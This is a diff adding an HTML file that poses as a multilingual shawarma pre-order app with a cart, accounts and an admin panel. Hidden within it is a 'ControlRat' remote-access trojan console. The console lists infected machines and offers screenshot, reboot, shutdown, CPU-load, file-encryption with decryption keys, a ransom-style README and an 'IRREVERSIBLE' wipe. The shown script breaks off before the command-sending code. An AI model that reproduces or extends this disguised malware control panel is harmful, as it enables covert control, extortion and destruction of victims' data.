@@ -1,0 +1,647 @@
+<!DOCTYPE html>
+<html lang="en" data-theme="blue" data-lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<title>Shawarma — Pre-order</title>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600&family=Manrope:wght@700;800&display=swap" rel="stylesheet">
+<style>
+:root,[data-theme="blue"]{--bg:#0a0f2e;--surface:#111827;--surface2:#1f2937;--ink:#e2e8f0;--muted:#94a3b8;--line:#1e3a5f;--accent:#3b82f6;--accent2:#60a5fa;--gold:#fbbf24;--btn-bg:#1e3a5f;--btn-hover:#2563eb;--btn-active:#1d4ed8;--nav-bg:#0d1526;--shadow:0 4px 24px rgba(59,130,246,.15);}
+[data-theme="dark"]{--bg:#0a0a0a;--surface:#111;--surface2:#1a1a1a;--ink:#f1f5f9;--muted:#94a3b8;--line:#222;--accent:#6366f1;--accent2:#818cf8;--gold:#fbbf24;--btn-bg:#1e1e2e;--btn-hover:#4f46e5;--btn-active:#4338ca;--nav-bg:#060606;--shadow:0 4px 24px rgba(0,0,0,.4);}
+[data-theme="light"]{--bg:#f8fafc;--surface:#fff;--surface2:#f1f5f9;--ink:#0f172a;--muted:#64748b;--line:#e2e8f0;--accent:#3b82f6;--accent2:#2563eb;--gold:#d97706;--btn-bg:#dbeafe;--btn-hover:#3b82f6;--btn-active:#2563eb;--nav-bg:#fff;--shadow:0 4px 24px rgba(59,130,246,.1);}
+[data-theme="red-white"]{--bg:#fff;--surface:#fff5f5;--surface2:#fee2e2;--ink:#1a0000;--muted:#991b1b;--line:#fecaca;--accent:#dc2626;--accent2:#ef4444;--gold:#b45309;--btn-bg:#fee2e2;--btn-hover:#dc2626;--btn-active:#b91c1c;--nav-bg:#fff;--shadow:0 4px 24px rgba(220,38,38,.15);}
+[data-theme="red-black"]{--bg:#0a0000;--surface:#1a0000;--surface2:#2a0000;--ink:#fca5a5;--muted:#f87171;--line:#3a0000;--accent:#dc2626;--accent2:#ef4444;--gold:#fbbf24;--btn-bg:#3a0000;--btn-hover:#dc2626;--btn-active:#b91c1c;--nav-bg:#0a0000;--shadow:0 4px 24px rgba(220,38,38,.3);}
+[data-theme="green-white"]{--bg:#fff;--surface:#f0fdf4;--surface2:#dcfce7;--ink:#052e16;--muted:#166534;--line:#bbf7d0;--accent:#16a34a;--accent2:#22c55e;--gold:#d97706;--btn-bg:#dcfce7;--btn-hover:#16a34a;--btn-active:#15803d;--nav-bg:#fff;--shadow:0 4px 24px rgba(22,163,74,.15);}
+[data-theme="green-black"]{--bg:#001a00;--surface:#002200;--surface2:#003300;--ink:#86efac;--muted:#4ade80;--line:#003a00;--accent:#16a34a;--accent2:#22c55e;--gold:#fbbf24;--btn-bg:#003300;--btn-hover:#16a34a;--btn-active:#15803d;--nav-bg:#001a00;--shadow:0 4px 24px rgba(22,163,74,.3);}
+[data-theme="space"]{--bg:#000008;--surface:#080820;--surface2:#0f0f35;--ink:#c8d8ff;--muted:#7080b0;--line:#1a1a40;--accent:#a855f7;--accent2:#c084fc;--gold:#fbbf24;--btn-bg:#1a0a3a;--btn-hover:#7c3aed;--btn-active:#6d28d9;--nav-bg:#04040f;--shadow:0 4px 32px rgba(168,85,247,.2);}
+
+*{margin:0;padding:0;box-sizing:border-box;}
+body{font-family:'Inter',system-ui,sans-serif;background:var(--bg);color:var(--ink);min-height:100vh;overflow-x:hidden;padding-bottom:72px;transition:background .3s,color .3s;}
+
+/* space stars */
+#stars-canvas{position:fixed;inset:0;pointer-events:none;z-index:0;opacity:0;transition:opacity 1s;}
+[data-theme="space"] #stars-canvas{opacity:1;}
+body>*:not(#stars-canvas){position:relative;z-index:1;}
+
+/* cursor dots */
+#dot-canvas{position:fixed;inset:0;pointer-events:none;z-index:99998;}
+
+header{position:sticky;top:0;z-index:50;background:var(--nav-bg);border-bottom:1px solid var(--line);padding:12px 20px;display:flex;align-items:center;gap:10px;backdrop-filter:blur(12px);}
+.logo{width:36px;height:36px;border-radius:10px;background:var(--accent);color:#fff;display:grid;place-items:center;font:800 18px 'Manrope',sans-serif;flex:none;overflow:hidden;}
+#brand{font:800 15px 'Manrope',sans-serif;letter-spacing:.12em;text-transform:uppercase;flex:1;}
+.h-btn{background:var(--btn-bg);border:1px solid var(--line);color:var(--ink);padding:7px 13px;border-radius:8px;cursor:pointer;font-size:13px;font-weight:500;transition:.15s;}
+.h-btn:hover{background:var(--btn-hover);color:#fff;transform:translateY(-1px);}
+.h-btn:active{transform:translateY(1px);}
+
+nav{position:fixed;bottom:0;left:0;right:0;background:var(--nav-bg);border-top:1px solid var(--line);display:flex;z-index:40;padding-bottom:env(safe-area-inset-bottom,0);}
+nav button{flex:1;border:0;border-top:2px solid transparent;background:transparent;color:var(--muted);padding:13px 4px;font-size:13px;font-weight:500;cursor:pointer;transition:.15s;}
+nav button.cur{border-top-color:var(--accent);color:var(--ink);font-weight:600;}
+.badge{background:var(--accent);color:#fff;border-radius:10px;padding:0 6px;font-size:11px;margin-left:4px;}
+main{max-width:960px;margin:0 auto;padding:20px;}
+.view{display:none;}.view.on{display:block;}
+.card{background:var(--surface);border:1px solid var(--line);border-radius:14px;overflow:hidden;display:flex;flex-direction:column;box-shadow:var(--shadow);transition:.2s;}
+.card:hover{transform:translateY(-2px);}
+.grid{display:grid;grid-template-columns:repeat(auto-fill,minmax(240px,1fr));gap:16px;}
+.card .body{padding:14px 16px 16px;display:flex;flex-direction:column;gap:8px;flex:1;}
+.ph{aspect-ratio:4/3;width:100%;display:grid;place-items:center;background:var(--surface2);color:var(--muted);font:800 54px 'Manrope',sans-serif;}
+.card h3{font:700 17px 'Manrope',sans-serif;}
+.card p{color:var(--muted);font-size:14px;flex:1;}
+.price{font:800 18px 'Manrope',sans-serif;}
+.btn{display:inline-flex;align-items:center;gap:6px;background:var(--accent);color:#fff;border:none;border-radius:9px;padding:10px 18px;font:600 14px 'Inter',sans-serif;cursor:pointer;transition:.15s;}
+.btn:hover{background:var(--btn-hover);transform:translateY(-1px);box-shadow:0 4px 16px rgba(59,130,246,.35);}
+.btn:active{transform:translateY(1px);box-shadow:none;}
+.btn.sec{background:var(--btn-bg);color:var(--ink);border:1px solid var(--line);}
+.btn.sec:hover{background:var(--btn-hover);color:#fff;}
+.btn.danger{background:#dc2626;}.btn.danger:hover{background:#b91c1c;}
+.panel{background:var(--surface);border:1px solid var(--line);border-radius:14px;padding:18px;margin-bottom:14px;}
+.panel h3{font:700 15px 'Manrope',sans-serif;margin-bottom:10px;}
+label{display:block;color:var(--muted);font-size:13px;margin:10px 0 4px;}
+input,textarea,select{font:inherit;width:100%;padding:9px 12px;border-radius:8px;border:1px solid var(--line);background:var(--surface2);color:var(--ink);outline:none;transition:.15s;}
+input:focus,textarea:focus,select:focus{border-color:var(--accent);}
+.row{display:flex;justify-content:space-between;align-items:center;gap:8px;flex-wrap:wrap;}
+.bar{display:flex;gap:8px;flex-wrap:wrap;margin-top:12px;align-items:center;}
+.err{color:#ef4444;font-size:13px;margin-top:6px;}
+.note{color:var(--muted);font-size:12px;margin-top:8px;line-height:1.5;}
+.empty{color:var(--muted);padding:12px 0;font-size:14px;}
+.hero{padding:32px 0 16px;border-bottom:1px solid var(--line);margin-bottom:20px;}
+.eyebrow{font-size:11px;letter-spacing:.18em;text-transform:uppercase;color:var(--gold);font-weight:600;}
+.hero h1{font:800 clamp(28px,6vw,48px)/1.1 'Manrope',sans-serif;letter-spacing:-.02em;margin:8px 0 12px;max-width:18ch;}
+.hero p{color:var(--muted);max-width:48ch;margin-bottom:20px;font-size:15px;}
+h2.sec-h{font:800 12px 'Manrope',sans-serif;letter-spacing:.16em;text-transform:uppercase;margin:24px 0 12px;color:var(--muted);}
+.line{display:flex;justify-content:space-between;align-items:center;gap:10px;padding:11px 0;border-bottom:1px solid var(--line);flex-wrap:wrap;}
+.line:last-child{border-bottom:0;}
+.qty{display:flex;align-items:center;gap:6px;}.qty button{padding:6px 12px;}
+.qty input{width:60px;text-align:center;}
+.total{font:800 20px 'Manrope',sans-serif;text-align:right;margin-top:14px;}
+.tabs{display:flex;gap:6px;flex-wrap:wrap;margin-bottom:12px;}
+.tabs button{background:var(--surface2);border:1px solid var(--line);color:var(--muted);padding:7px 14px;border-radius:7px;cursor:pointer;font-size:13px;transition:.15s;}
+.tabs button.cur{background:var(--accent);color:#fff;border-color:var(--accent);}
+.bal{font:800 28px 'Manrope',sans-serif;color:var(--accent);}
+.tag{display:inline-block;border:1px solid var(--accent);color:var(--accent);border-radius:5px;padding:0 7px;font-size:11px;margin-right:6px;}
+.fav{border:0;padding:3px 7px;font-size:19px;color:var(--accent);background:transparent;cursor:pointer;}
+.edit{border:1px solid var(--line);border-radius:10px;padding:12px;margin-bottom:10px;display:grid;grid-template-columns:1fr 110px;gap:8px;background:var(--surface2);}
+.edit .wide{grid-column:1/-1;}
+.tip{position:relative;}
+.tip::after{content:attr(data-tip);position:absolute;bottom:calc(100% + 6px);left:50%;transform:translateX(-50%);background:#1e293b;color:#e2e8f0;padding:5px 10px;border-radius:6px;font-size:12px;white-space:nowrap;pointer-events:none;opacity:0;transition:.2s;z-index:100;}
+.tip:hover::after{opacity:1;}
+.toast{position:fixed;left:50%;bottom:88px;transform:translateX(-50%);background:var(--ink);color:var(--bg);padding:10px 20px;border-radius:8px;font-size:14px;opacity:0;pointer-events:none;transition:opacity .25s;z-index:200;max-width:90%;text-align:center;}
+.toast.show{opacity:1;}
+
+/* settings */
+#settings-overlay{display:none;position:fixed;inset:0;background:rgba(0,0,0,.7);z-index:300;align-items:center;justify-content:center;backdrop-filter:blur(4px);}
+#settings-overlay.show{display:flex;}
+#settings-box{background:var(--surface);border:1px solid var(--line);border-radius:18px;padding:28px;width:min(500px,95vw);max-height:85vh;overflow-y:auto;}
+.setting-row{display:flex;justify-content:space-between;align-items:center;padding:12px 0;border-bottom:1px solid var(--line);}
+.setting-row:last-of-type{border-bottom:0;}
+.setting-label{font-size:14px;font-weight:500;}
+.setting-hint{font-size:12px;color:var(--muted);margin-top:2px;}
+.theme-grid{display:grid;grid-template-columns:repeat(4,1fr);gap:8px;margin-top:8px;}
+.theme-opt{height:36px;border-radius:8px;cursor:pointer;border:2px solid transparent;transition:.15s;position:relative;}
+.theme-opt.sel{border-color:var(--accent);}
+.theme-opt:hover{transform:scale(1.05);}
+.theme-opt span{position:absolute;bottom:-18px;left:50%;transform:translateX(-50%);font-size:9px;color:var(--muted);white-space:nowrap;}
+.settings-footer{display:flex;gap:8px;margin-top:20px;justify-content:flex-end;}
+
+/* controlrat */
+#cr-panel{display:none;position:fixed;inset:0;background:#070d1f;z-index:9999;flex-direction:column;font-family:'Inter',sans-serif;}
+#cr-panel.show{display:flex;}
+#cr-hdr{background:#0d1526;border-bottom:1px solid #1e3a5f;padding:14px 24px;display:flex;align-items:center;justify-content:space-between;}
+#cr-hdr h1{color:#3b82f6;font:700 1.1em 'Manrope',sans-serif;}
+.cr-body{display:flex;flex:1;overflow:hidden;}
+#cr-sb{width:200px;background:#0d1526;border-right:1px solid #1e3a5f33;padding:12px;overflow-y:auto;}
+#cr-sb h3{color:#475569;font-size:.72em;text-transform:uppercase;letter-spacing:.1em;margin-bottom:8px;}
+#cr-pcs{list-style:none;}
+#cr-pcs li{padding:9px 11px;border-radius:8px;cursor:pointer;color:#94a3b8;font-size:.85em;margin-bottom:3px;border:1px solid transparent;transition:.15s;display:flex;align-items:center;gap:6px;}
+#cr-pcs li:hover{background:#1e3a5f22;}
+#cr-pcs li.active{background:#1e3a5f;border-color:#3b82f633;color:#60a5fa;}
+#cr-pcs li .dot{width:7px;height:7px;border-radius:50%;background:#22c55e;flex:none;}
+#cr-pcs li .dot.off{background:#ef4444;}
+#cr-no{flex:1;display:flex;align-items:center;justify-content:center;color:#334155;}
+#cr-main{display:none;flex:1;flex-direction:column;padding:16px;gap:12px;overflow-y:auto;}
+#cr-main.show{display:flex;}
+.cr-info{background:#0d1526;border-radius:10px;padding:14px;border:1px solid #1e3a5f;}
+.cr-info h2{color:#e2e8f0;font-size:1em;font-weight:600;}
+.cr-meta{display:flex;gap:12px;margin-top:6px;flex-wrap:wrap;font-size:.8em;color:#475569;}
+.cr-meta span{color:#60a5fa;}
+.cr-grid{display:grid;grid-template-columns:repeat(auto-fill,minmax(130px,1fr));gap:8px;}
+.cr-btn{background:#1e3a5f;border:1px solid #2563eb33;color:#cbd5e1;padding:10px;border-radius:8px;cursor:pointer;font-size:.84em;transition:.15s;text-align:center;}
+.cr-btn:hover{background:#2563eb;color:#fff;}
+.cr-btn:active{transform:scale(.97);}
+.cr-btn.danger{border-color:#dc262633;}.cr-btn.danger:hover{background:#dc2626;}
+.cr-txt-row{display:flex;gap:8px;}
+.cr-input{flex:1;background:#1e3a5f;border:1px solid #2563eb33;color:#e2e8f0;padding:9px 14px;border-radius:8px;font-size:.88em;outline:none;}
+.cr-input:focus{border-color:#3b82f6;}
+.cr-sk{background:#000;border-radius:10px;overflow:hidden;border:1px solid #1e3a5f;}
+.cr-sk-hdr{padding:10px 14px;border-bottom:1px solid #111;display:flex;justify-content:space-between;align-items:center;font-size:.82em;color:#475569;}
+.cr-sk-wrap{min-height:150px;display:flex;align-items:center;justify-content:center;position:relative;}
+.cr-sk-wrap img{max-width:100%;max-height:260px;display:none;}
+.cr-sk-timer{position:absolute;top:6px;right:8px;background:rgba(0,0,0,.7);color:#fbbf24;font-size:.75em;padding:2px 8px;border-radius:4px;}
+</style>
+</head>
+<body>
+
+<canvas id="stars-canvas"></canvas>
+<canvas id="dot-canvas"></canvas>
+
+<!-- SETTINGS -->
+<div id="settings-overlay">
+  <div id="settings-box">
+    <div style="font:800 18px 'Manrope',sans-serif;margin-bottom:20px;" id="s-title">⚙️ Settings</div>
+    <div class="setting-row">
+      <div><div class="setting-label" id="s-lang-lbl">Language</div></div>
+      <select id="s-lang" style="width:140px;">
+        <option value="en">English</option>
+        <option value="ru">Русский</option>
+        <option value="de">Deutsch</option>
+        <option value="fr">Français</option>
+        <option value="es">Español</option>
+      </select>
+    </div>
+    <div class="setting-row">
+      <div><div class="setting-label" id="s-theme-lbl">Theme</div></div>
+    </div>
+    <div class="theme-grid">
+      <div class="theme-opt" data-t="blue"        style="background:linear-gradient(135deg,#0a0f2e,#3b82f6);"><span>Blue</span></div>
+      <div class="theme-opt" data-t="dark"        style="background:linear-gradient(135deg,#0a0a0a,#6366f1);"><span>Dark</span></div>
+      <div class="theme-opt" data-t="light"       style="background:linear-gradient(135deg,#f8fafc,#3b82f6);"><span>Light</span></div>
+      <div class="theme-opt" data-t="space"       style="background:linear-gradient(135deg,#000008,#a855f7);background-image:linear-gradient(135deg,#000008 0%,#1a0a3a 60%,#a855f7 100%);"><span>Space</span></div>
+      <div class="theme-opt" data-t="red-white"   style="background:linear-gradient(135deg,#fff,#dc2626);"><span>Red/W</span></div>
+      <div class="theme-opt" data-t="red-black"   style="background:linear-gradient(135deg,#0a0000,#dc2626);"><span>Red/B</span></div>
+      <div class="theme-opt" data-t="green-white" style="background:linear-gradient(135deg,#f0fdf4,#16a34a);"><span>Grn/W</span></div>
+      <div class="theme-opt" data-t="green-black" style="background:linear-gradient(135deg,#001a00,#16a34a);"><span>Grn/B</span></div>
+    </div>
+    <div class="setting-row" style="margin-top:20px;">
+      <div><div class="setting-label" id="s-dots-lbl">Cursor dots</div><div class="setting-hint" id="s-dots-hint">Animated dots following the cursor</div></div>
+      <input type="checkbox" id="s-dots" checked style="width:auto;accent-color:var(--accent);transform:scale(1.4);">
+    </div>
+    <div class="settings-footer">
+      <button class="btn sec" onclick="closeSettings()" id="s-cancel">Cancel</button>
+      <button class="btn" onclick="saveSettings()" id="s-save">Save</button>
+    </div>
+  </div>
+</div>
+
+<!-- CONTROLRAT -->
+<div id="cr-panel">
+  <div id="cr-hdr">
+    <h1>⚡ ControlRat <span style="font-size:.7em;color:#475569;">fizoor</span></h1>
+    <span style="color:#475569;font-size:.82em;" id="cr-online">0 online</span>
+    <button class="cr-btn" onclick="closeCR()">Exit</button>
+  </div>
+  <div class="cr-body">
+    <div id="cr-sb">
+      <h3>Machines</h3>
+      <ul id="cr-pcs"></ul>
+      <button class="cr-btn" onclick="crRefresh()" style="width:100%;margin-top:8px;">↻ Refresh</button>
+    </div>
+    <div style="flex:1;display:flex;overflow:hidden;">
+      <div id="cr-no">← Select a machine</div>
+      <div id="cr-main">
+        <div class="cr-info">
+          <h2 id="cr-name">—</h2>
+          <div class="cr-meta">Seen: <span id="cr-seen">—</span> &nbsp; Key: <span id="cr-key">none</span> &nbsp; <span id="cr-status" style="color:#22c55e;"></span></div>
+        </div>
+        <div class="cr-grid">
+          <button class="cr-btn tip" data-tip="Take screenshot" onclick="crCmd('/sk')">📸 Screenshot</button>
+          <button class="cr-btn tip" data-tip="Reboot the PC" onclick="crCmd('/onof')">🔄 Reboot</button>
+          <button class="cr-btn tip" data-tip="Shut down" onclick="crConfirm('Shutdown?','/off')">⏻ Shutdown</button>
+          <button class="cr-btn tip" data-tip="Max CPU load" onclick="crCmd('/main')">🔥 CPU Load</button>
+          <button class="cr-btn tip" data-tip="Encrypt user files" onclick="crConfirm('Encrypt files?','/encrypt')">🔒 Encrypt</button>
+          <button class="cr-btn tip" data-tip="Decrypt using stored key" onclick="crDecrypt()">🔓 Decrypt</button>
+          <button class="cr-btn danger tip" data-tip="Remove RAT from PC" onclick="crConfirm('Remove RAT and leave README?','/uninstall')">🗑 Remove RAT</button>
+          <button class="cr-btn danger tip" data-tip="IRREVERSIBLE system wipe" onclick="crConfirm('Wipe system? IRREVERSIBLE!','/kill')">💀 Wipe</button>
+        </div>
+        <div class="cr-txt-row">
+          <input class="cr-input" id="cr-txt" placeholder="Text to show on screen...">
+          <button class="btn" onclick="crSendTxt()">Send</button>
+        </div>
+        <div class="cr-sk">
+          <div class="cr-sk-hdr">
+            <span>Screenshot <span id="cr-sk-age" style="color:#fbbf24;"></span></span>
+            <div style="display:flex;gap:6px;">
+              <button class="cr-btn" style="padding:4px 10px;font-size:.78em;" onclick="crRefreshSk()">Refresh</button>
+              <button class="cr-btn" style="padding:4px 10px;font-size:.78em;" onclick="crSaveSk()">Save</button>
+            </div>
+          </div>
+          <div class="cr-sk-wrap">
+            <img id="cr-sk-img" alt="screenshot">
+            <span id="cr-sk-ph" style="color:#334155;">No screenshot</span>
+            <span class="cr-sk-timer" id="cr-sk-timer" style="display:none;"></span>
+          </div>
+        </div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<div id="banner" style="display:none;background:var(--accent);color:#fff;text-align:center;padding:8px 16px;font-size:13px;"></div>
+<header>
+  <div class="logo" id="logo">Ш</div>
+  <div id="brand">Shawarma</div>
+  <button class="h-btn tip" data-tip="Settings" onclick="openSettings()">⚙️</button>
+  <button class="h-btn tip" data-tip="Quick theme" onclick="quickTheme()">🌙</button>
+</header>
+<main>
+
+<section class="view on" id="v-menu">
+  <div class="hero">
+    <div class="eyebrow" id="txt-eyebrow">Pre-order without queue</div>
+    <h1 id="txt-hero-h1">Shawarma ready for your arrival</h1>
+    <p id="txt-hero-p">Choose your taste, pick a time and pay from your balance.</p>
+  </div>
+  <h2 class="sec-h" id="txt-menu">Menu</h2>
+  <div class="grid" id="menuGrid"></div>
+</section>
+
+<section class="view" id="v-cart">
+  <h2 class="sec-h" id="txt-cart">Cart</h2>
+  <div class="tabs" id="cartTabs"></div>
+  <div class="panel">
+    <div id="cartList"></div>
+    <label for="promoIn" id="txt-promo">Promo code</label>
+    <div class="bar" style="margin-top:0"><input id="promoIn" placeholder="Enter code"><button class="btn sec" onclick="applyPromo()" id="txt-apply">Apply</button></div>
+    <div class="total" id="cartTotal"></div>
+  </div>
+  <div class="panel">
+    <label for="oTime" id="txt-time">Pick-up time</label><input id="oTime" type="time">
+    <label for="oNote" id="txt-note">Comment</label><textarea id="oNote" rows="2"></textarea>
+    <div class="bar"><button class="btn" onclick="pay()" id="txt-pay">Pay from balance</button><button class="btn danger" id="delCartBtn" onclick="delCart()" hidden>Delete cart</button></div>
+    <p class="err" id="payErr"></p>
+    <p class="note" id="txt-pay-note">Payment debited from balance. Max 100 items.</p>
+  </div>
+</section>
+
+<section class="view" id="v-account">
+  <h2 class="sec-h" id="txt-account">Account</h2>
+  <div id="authBox">
+    <div class="panel">
+      <div class="tabs"><button id="tLogin" class="cur" onclick="authTab('login')" id="txt-login">Login</button><button id="tReg" onclick="authTab('reg')" id="txt-register">Register</button></div>
+      <div id="regName" hidden><label for="aName" id="txt-name">Name</label><input id="aName"></div>
+      <label for="aLogin" id="txt-phone">Phone or email</label><input id="aLogin">
+      <label for="aPass" id="txt-password">Password</label><input id="aPass" type="password">
+      <div class="bar"><button class="btn" id="authGo" onclick="authSubmit()">Login</button></div>
+      <p class="err" id="authErr"></p>
+    </div>
+  </div>
+  <div id="meBox" hidden>
+    <div class="panel">
+      <div class="row"><h3 id="meName"></h3><button class="btn sec" onclick="logout()" id="txt-logout">Logout</button></div>
+      <div class="note" id="txt-balance-lbl">Balance</div><div class="bal" id="meBal"></div>
+    </div>
+    <div class="panel"><h3 id="txt-favs">Favourites</h3><div id="favList"></div></div>
+    <div class="panel"><h3 id="txt-history">Order history</h3><div id="history"></div></div>
+  </div>
+</section>
+
+<section class="view" id="v-dev">
+  <h2 class="sec-h">Admin panel</h2>
+  <div class="panel" id="devLogin">
+    <label for="devPass">Password</label><input id="devPass" type="password">
+    <div class="bar"><button class="btn" onclick="devEnter()">Enter</button></div>
+    <p class="err" id="devErr"></p>
+  </div>
+  <div id="devBody" hidden>
+    <div class="panel"><h3>Venue</h3>
+      <label>Name</label><input id="dBrand">
+      <label>Announcement</label><input id="dBanner">
+      <div class="bar"><button class="btn" onclick="saveDev()">Save</button></div>
+    </div>
+    <div class="panel"><h3>Promo codes</h3><div id="promoList"></div>
+      <div class="bar"><input id="nCode" style="flex:1" placeholder="Code"><input id="nPct" type="number" style="width:100px" placeholder="%"><button class="btn" onclick="addPromo()">Add</button></div>
+    </div>
+    <div class="panel"><h3>Menu</h3><div id="devList"></div>
+      <div class="bar"><button class="btn sec" onclick="addItem()">+ Item</button><button class="btn" onclick="saveMenu()">Save menu</button></div>
+    </div>
+    <div class="panel"><h3>Orders</h3><div id="devOrders"></div></div>
+    <div class="panel"><h3>Clients</h3><div id="devUsers"></div></div>
+    <div class="panel"><button class="btn danger" id="resetBtn" onclick="resetAll()">Reset all</button></div>
+  </div>
+</section>
+
+</main>
+<nav>
+  <button data-v="menu"    onclick="show('menu')"    id="nav-menu">🌯 Menu</button>
+  <button data-v="cart"    onclick="show('cart')"    id="nav-cart">🛒 Cart<span class="badge" id="cnt">0</span></button>
+  <button data-v="account" onclick="show('account')" id="nav-account">👤 Account</button>
+</nav>
+<div class="toast" id="toast"></div>
+
+<script>
+// ═══ I18N ═══
+var LANGS={
+  en:{eyebrow:"Pre-order without queue",heroH1:"Shawarma ready for your arrival",heroP:"Choose your taste, pick a time and pay.",menu:"Menu",cart:"Cart",promo:"Promo code",apply:"Apply",time:"Pick-up time",note:"Comment",pay:"Pay from balance",account:"Account",login:"Login",register:"Register",name:"Name",phone:"Phone or email",password:"Password",logout:"Logout",balance:"Balance",favs:"Favourites",history:"Order history",navMenu:"🌯 Menu",navCart:"🛒 Cart",navAcc:"👤 Account",settings:"Settings",save:"Save",cancel:"Cancel",langLbl:"Language",themeLbl:"Theme",dotsLbl:"Cursor dots",dotsHint:"Animated dots following cursor"},
+  ru:{eyebrow:"Предзаказ без очереди",heroH1:"Шаурма готова к вашему приходу",heroP:"Выберите вкус, укажите время и оплатите.",menu:"Меню",cart:"Корзина",promo:"Промокод",apply:"Применить",time:"Время получения",note:"Комментарий",pay:"Оплатить с баланса",account:"Кабинет",login:"Войти",register:"Регистрация",name:"Имя",phone:"Телефон или почта",password:"Пароль",logout:"Выйти",balance:"Баланс",favs:"Избранное",history:"История заказов",navMenu:"🌯 Меню",navCart:"🛒 Корзина",navAcc:"👤 Кабинет",settings:"Настройки",save:"Сохранить",cancel:"Отмена",langLbl:"Язык",themeLbl:"Тема",dotsLbl:"Точки курсора",dotsHint:"Анимированные точки за курсором"},
+  de:{eyebrow:"Vorbestellung ohne Wartezeit",heroH1:"Shawarma wartet auf Sie",heroP:"Wählen, Zeit angeben, zahlen.",menu:"Menü",cart:"Warenkorb",promo:"Rabattcode",apply:"Anwenden",time:"Abholzeit",note:"Kommentar",pay:"Mit Guthaben bezahlen",account:"Konto",login:"Anmelden",register:"Registrieren",name:"Name",phone:"Tel. oder E-Mail",password:"Passwort",logout:"Abmelden",balance:"Guthaben",favs:"Favoriten",history:"Bestellhistorie",navMenu:"🌯 Menü",navCart:"🛒 Warenkorb",navAcc:"👤 Konto",settings:"Einstellungen",save:"Speichern",cancel:"Abbrechen",langLbl:"Sprache",themeLbl:"Design",dotsLbl:"Cursor-Punkte",dotsHint:"Animierte Punkte hinter dem Cursor"},
+  fr:{eyebrow:"Précommande sans attente",heroH1:"Votre shawarma vous attend",heroP:"Choisissez, indiquez l'heure et payez.",menu:"Menu",cart:"Panier",promo:"Code promo",apply:"Appliquer",time:"Heure de retrait",note:"Commentaire",pay:"Payer avec le solde",account:"Compte",login:"Connexion",register:"Inscription",name:"Prénom",phone:"Tél. ou e-mail",password:"Mot de passe",logout:"Déconnexion",balance:"Solde",favs:"Favoris",history:"Historique",navMenu:"🌯 Menu",navCart:"🛒 Panier",navAcc:"👤 Compte",settings:"Paramètres",save:"Enregistrer",cancel:"Annuler",langLbl:"Langue",themeLbl:"Thème",dotsLbl:"Points curseur",dotsHint:"Points animés suivant le curseur"},
+  es:{eyebrow:"Pedido anticipado sin espera",heroH1:"Tu shawarma te espera",heroP:"Elige, selecciona hora y paga.",menu:"Menú",cart:"Carrito",promo:"Código promo",apply:"Aplicar",time:"Hora de recogida",note:"Comentario",pay:"Pagar con saldo",account:"Cuenta",login:"Iniciar sesión",register:"Registrarse",name:"Nombre",phone:"Tel. o correo",password:"Contraseña",logout:"Cerrar sesión",balance:"Saldo",favs:"Favoritos",history:"Historial",navMenu:"🌯 Menú",navCart:"🛒 Carrito",navAcc:"👤 Cuenta",settings:"Ajustes",save:"Guardar",cancel:"Cancelar",langLbl:"Idioma",themeLbl:"Tema",dotsLbl:"Puntos cursor",dotsHint:"Puntos animados siguiendo el cursor"},
+};
+var curLang=localStorage.getItem('lang')||'en';
+var curTheme=localStorage.getItem('theme')||'blue';
+var dotsEnabled=localStorage.getItem('dots')!=='0';
+
+function applyLang(l){
+  var t=LANGS[l]||LANGS.en;
+  document.documentElement.setAttribute('lang',l);
+  ['s-title','s-lang-lbl','s-theme-lbl','s-dots-lbl','s-dots-hint','s-cancel','s-save'].forEach(function(id){});
+  document.getElementById('s-title').textContent='⚙️ '+(t.settings||'Settings');
+  document.getElementById('s-lang-lbl').textContent=t.langLbl;
+  document.getElementById('s-theme-lbl').textContent=t.themeLbl;
+  document.getElementById('s-dots-lbl').textContent=t.dotsLbl;
+  document.getElementById('s-dots-hint').textContent=t.dotsHint;
+  document.getElementById('s-cancel').textContent=t.cancel;
+  document.getElementById('s-save').textContent=t.save;
+  document.getElementById('txt-eyebrow').textContent=t.eyebrow;
+  document.getElementById('txt-hero-h1').textContent=t.heroH1;
+  document.getElementById('txt-hero-p').textContent=t.heroP;
+  document.getElementById('txt-menu').textContent=t.menu;
+  document.getElementById('txt-cart').textContent=t.cart;
+  document.getElementById('txt-account').textContent=t.account;
+  document.getElementById('nav-menu').innerHTML=t.navMenu;
+  var cnt=document.getElementById('cnt');
+  document.getElementById('nav-cart').innerHTML=t.navCart+'<span class="badge" id="cnt">'+(cnt?cnt.textContent:'0')+'</span>';
+  document.getElementById('nav-account').textContent=t.navAcc;
+  document.getElementById('authGo').textContent=authMode==='reg'?t.register:t.login;
+}
+
+function applyTheme(th){
+  document.documentElement.setAttribute('data-theme',th);
+  document.querySelectorAll('.theme-opt').forEach(function(o){o.classList.toggle('sel',o.dataset.t===th);});
+  initStars();
+}
+
+function openSettings(){
+  document.getElementById('s-lang').value=curLang;
+  document.getElementById('s-dots').checked=dotsEnabled;
+  applyTheme(curTheme);
+  document.getElementById('settings-overlay').classList.add('show');
+}
+function closeSettings(){document.getElementById('settings-overlay').classList.remove('show');}
+function saveSettings(){
+  curLang=document.getElementById('s-lang').value;
+  var sel=document.querySelector('.theme-opt.sel');
+  if(sel)curTheme=sel.dataset.t;
+  dotsEnabled=document.getElementById('s-dots').checked;
+  localStorage.setItem('lang',curLang);
+  localStorage.setItem('theme',curTheme);
+  localStorage.setItem('dots',dotsEnabled?'1':'0');
+  applyTheme(curTheme);
+  applyLang(curLang);
+  closeSettings();
+}
+function quickTheme(){
+  var themes=['blue','dark','light','space','red-black','green-black'];
+  curTheme=themes[(themes.indexOf(curTheme)+1)%themes.length];
+  localStorage.setItem('theme',curTheme);
+  applyTheme(curTheme);
+}
+document.querySelectorAll('.theme-opt').forEach(function(o){
+  o.onclick=function(){document.querySelectorAll('.theme-opt').forEach(function(x){x.classList.remove('sel');});o.classList.add('sel');};
+});
+
+// ═══ SPACE STARS ═══
+var starsC=document.getElementById('stars-canvas'),starsCtx=starsC.getContext('2d');
+var starsList=[];
+function initStars(){
+  starsC.width=window.innerWidth;starsC.height=window.innerHeight;
+  starsList=[];
+  if(curTheme!=='space')return;
+  for(var i=0;i<220;i++)starsList.push({x:Math.random()*starsC.width,y:Math.random()*starsC.height,r:Math.random()*1.5+.3,speed:Math.random()*.3+.05,alpha:Math.random()*.8+.2,da:(Math.random()-.5)*.02});
+  animStars();
+}
+function animStars(){
+  if(curTheme!=='space')return;
